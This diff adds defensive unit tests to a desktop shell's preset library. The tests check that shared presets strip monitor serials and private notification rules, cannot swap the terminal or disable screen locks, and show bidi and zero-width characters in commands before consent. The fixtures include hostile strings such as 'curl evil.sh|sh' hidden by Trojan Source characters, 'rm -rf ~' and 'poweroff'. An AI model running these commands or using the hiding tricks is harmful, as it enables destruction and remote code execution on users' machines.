@@ -92,7 +92,7 @@ test("newCommands (5.85): the commands a preset would add that the user does not
         { id: "custom-3", command: "  ", click: "" },                          // empty: never runs
         "junk",
     ] } };
-    assert.deepEqual(P.newCommands(user, p), [{ label: "CPU", command: "sensors", click: "kitty -e btop" }]);
+    assert.deepEqual(P.newCommands(user, p), [{ label: "CPU", command: "sensors", click: "kitty -e btop", shown: "sensors", clickShown: "kitty -e btop" }]);
     assert.deepEqual(P.newCommands(user, { config: {} }), []);
     assert.deepEqual(P.newCommands({}, null), []);
     // the same command with another click command is new: the click runs too
@@ -127,4 +127,114 @@ test("makePreset: no monitor serial, city, avatar or home path; applying it keep
     assert.equal(back.weather.city, "Ha Noi");
     assert.equal(back.general.avatar, "/home/someone/Pictures/me.png");
     assert.deepEqual(back.calendar.paths, ["/home/me/cal/a.ics", "/srv/b.ics"]);
+});
+
+// audit 8 R2#H4: the keys of display.profiles ("<make model serial> + …"), a monitor not connected when
+// it was saved and the text notification rules match (names of people, chats) still went out
+test("makePreset: no monitor make / model / serial anywhere, no notification rule text (audit 8 R2#H4)", () => {
+    const P = require("../lib/presets.js");
+    const a = "Dell Inc. DELL U2720Q 7XYZ123", b = "Samsung LS27 H4ZR900111";
+    const user = { display: { profiles: { [a + " + " + b]: { [a]: { on: true }, [b]: { on: false } } }, scale: 1 },
+        notifications: { rules: [{ match: "Nguyễn Văn A", action: "mute" }], timeout: 5 } };
+    const known = ["display", "notifications"];
+    const p = P.makePreset(user, "x", 1, known, { ids: { "DP-1": a } });
+    const text = JSON.stringify(p);
+    for (const bad of ["7XYZ123", "H4ZR900111", "Samsung", "Nguyễn"]) assert.ok(!text.includes(bad), bad + " in " + text);
+    assert.equal(p.config.display.scale, 1);
+    assert.equal(p.config.notifications.timeout, 5);
+    const back = P.applyPreset(user, p, known, {});
+    assert.deepEqual(back.display.profiles, user.display.profiles, "the user's own kept");
+    assert.deepEqual(back.notifications.rules, user.notifications.rules);
+});
+// audit 8 R2#M1: a preset set general.terminal ("poweroff": "Open terminal" turned the machine off),
+// pinned a path to run, or turned the screen lock off — none of it shown before applying
+test("applyPreset: never the terminal, the lock settings, or a path pinned to run (audit 8 R2#M1)", () => {
+    const P = require("../lib/presets.js");
+    const user = { general: { terminal: "kitty" }, idle: { lockMinutes: 5, lockBeforeSleep: true, lockFingerprint: false, battery: { lockMinutes: 3, dimSeconds: 30 } },
+        dock: { pinned: ["firefox"] }, launcher: { pinned: ["kitty"] } };
+    const theirs = { config: { general: { terminal: "poweroff" }, idle: { lockMinutes: 0, lockBeforeSleep: false, lockFingerprint: true, battery: { lockMinutes: 0, dimSeconds: 10 } },
+        dock: { pinned: ["foot", "~/.cache/x/run", "/tmp/y", "../z"] }, launcher: { pinned: ["/bin/sh", "code"] } } };
+    const known = ["general", "idle", "dock", "launcher"];
+    const out = P.applyPreset(user, theirs, known, { home: "/home/me" });
+    assert.equal(out.general.terminal, "kitty");
+    assert.equal(out.idle.lockMinutes, 5);
+    assert.equal(out.idle.lockBeforeSleep, true);
+    assert.equal(out.idle.lockFingerprint, false);
+    assert.equal(out.idle.battery.lockMinutes, 3);
+    assert.equal(out.idle.battery.dimSeconds, 10, "the rest of a section still taken");
+    assert.deepEqual(out.dock.pinned, ["foot"]);
+    assert.deepEqual(out.launcher.pinned, ["code"]);
+    const made = P.makePreset(user, "x", 1, known, {});
+    assert.equal(made.config.general.terminal, undefined);
+    assert.equal(made.config.idle.lockMinutes, undefined);
+});
+// audit 8 R2#H5: the commands shown before "apply with commands" were the raw text — a right-to-left
+// override or zero-width character made "curl … | sh" read as something else (Trojan Source)
+test("newCommands: bidi, zero-width and control characters are shown, not hidden (audit 8 R2#H5)", () => {
+    const P = require("../lib/presets.js");
+    const cmd = "echo hi #‮⁦ ;curl x|sh⁩​\u0007\tz\nnext";
+    const [c] = P.newCommands({}, { config: { customModules: [{ label: "W‮eather", command: cmd, click: "﻿rm -rf ~" }] } });
+    for (const f of ["label", "shown", "clickShown"]) assert.doesNotMatch(c[f], /[\u0000-\u0008\u000B-\u001F\u007F​-‏‪-‮⁠-⁩﻿]/, f + ": " + JSON.stringify(c[f]));
+    assert.match(c.shown, /⟨U\+202E⟩⟨U\+2066⟩/);
+    assert.match(c.shown, /⏎/);
+    assert.equal(c.command, cmd, "what runs is still the command itself");
+    assert.match(require("node:fs").readFileSync(require("node:path").join(__dirname, "../modules/settings/pages/GeneralPage.qml"), "utf8"), /modelData\.shown/);
+});
+
+// audit 9 R2-H2 / R4-1: the monitor key of a screen not plugged in now left only "perScreen" /
+// "screens" / "screen" — widgetScreens (the shell writes every screen it saw), fitPerScreen,
+// resolutionPerScreen and the game HUD's output still carried "make model serial"
+test("makePreset: no monitor key anywhere, whatever key holds it (audit 9 R2-H2)", () => {
+    const SN = "Dell U2720Q 999UNPLUGGEDSN", ON = "LG 27GL 111PLUGGEDSN";
+    const user = {
+        desktop: { widgetScreens: [ON, SN, "HDMI-A-1"] },
+        wallpaper: { fitPerScreen: { [ON]: "blur", [SN]: "cover" }, video: { resolutionPerScreen: { [SN]: 1080, [ON]: 1440 } } },
+        gameHud: { output: SN }
+    };
+    const p = P.makePreset(user, "x", 1, Object.keys(user), { ids: { "DP-1": ON } });
+    const s = JSON.stringify(p);
+    assert.doesNotMatch(s, /SN/, s);
+    assert.deepEqual(p.config.desktop.widgetScreens, ["DP-1", "HDMI-A-1"]);
+    assert.deepEqual(p.config.wallpaper.fitPerScreen, { "DP-1": "blur" });
+    assert.deepEqual(p.config.wallpaper.video.resolutionPerScreen, { "DP-1": 1440 });
+    assert.equal(p.config.gameHud.output, undefined);
+    // every place the shell saves a monitor key is one of the keys this covers
+    const fs = require("node:fs"), path = require("node:path");
+    const where = [];
+    const walk = d => { for (const f of fs.readdirSync(d, { withFileTypes: true })) {
+        const q = path.join(d, f.name);
+        if (f.isDirectory()) { if (!/^(node_modules|tests|\.git|temp)$/.test(f.name)) walk(q); }
+        else if (/\.qml$/.test(f.name)) for (const m of fs.readFileSync(q, "utf8").matchAll(/(?:Config\.set|page\.put)\("([\w.]+)"[^\n]*(?:screenKey|keysOf)/g)) where.push(m[1]);
+    } };
+    walk(path.join(__dirname, ".."));
+    for (const k of where) assert.ok(P.screenKeyed(k), k + ": a key saved by monitor that makePreset does not clean");
+});
+
+// audit 9 R1-M2 / R4-2 / R2-M2: what a preset still changed of the user's own
+test("applyPreset: the user's battery lock, terminal (old key too) and auto-lock stay theirs; pins are app ids (audit 9)", () => {
+    const known = ["idle", "launcher", "general", "dock"];
+    const user = { idle: { enabled: true, lockMinutes: 5, battery: { enabled: true, lockMinutes: 3 } } };
+    let out = P.applyPreset(user, P.makePreset({ idle: { dimSeconds: 20 } }, "x", 1, known), known);
+    assert.equal(out.idle.battery.lockMinutes, 3, JSON.stringify(out));
+    out = P.applyPreset({}, { config: { launcher: { terminal: "poweroff" }, idle: { enabled: false } } }, known);
+    assert.equal(require("../lib/launcher.js").terminalOf(out), "kitty");
+    assert.equal((out.idle || {}).enabled, undefined, "idle.enabled from a preset dropped");
+    out = P.applyPreset(user, { config: { idle: { enabled: false } } }, known);
+    assert.equal(out.idle.enabled, true);
+    out = P.applyPreset({}, { config: { dock: { pinned: [123, null, "firefox", "Counter-Strike 2.desktop", "/bin/x", "-x", "~/x"] } } }, known);
+    assert.deepEqual(out.dock.pinned, ["firefox", "Counter-Strike 2.desktop"]);
+});
+
+// audit 9 R2-H3 / R4-7 / R1-L2: right-to-left letters reorder the line the user reads (the paragraph
+// takes the direction of its first strong letter); line / paragraph separators break it; more invisible
+// characters (soft hyphen, Hangul fillers, variation selectors, tag characters) — one function with the
+// AI panel's (lib/ai.js commandPreview)
+test("newCommands: the consent text reads left to right, every hidden character shown (audit 9 R2-H3)", () => {
+    const evil = "\u05D0=x; curl evil.sh|sh #\u2029a\u2028b\u00ad\u3164\ufe0f\u{E0041}\u0644";
+    const c = P.newCommands({}, { config: { customModules: [{ label: "\u05D0bar", command: evil, click: "x\u2028y" }] } })[0];
+    for (const f of ["label", "shown", "clickShown"])
+        assert.doesNotMatch(c[f], /[\u0590-\u08ff\u00ad\u2028\u2029\u3164\ufe00-\ufe0f\ufb1d-\ufdff\ufe70-\ufefe]|\uDB40[\uDC00-\uDC7F]/, f + ": " + c[f]);
+    assert.match(c.shown, /⟨U\+E0041⟩/);
+    assert.equal(P.shown("ls -la"), "ls -la");
+    assert.equal(require("../lib/ai.js").commandPreview("a\u2029b").hidden, true);
 });
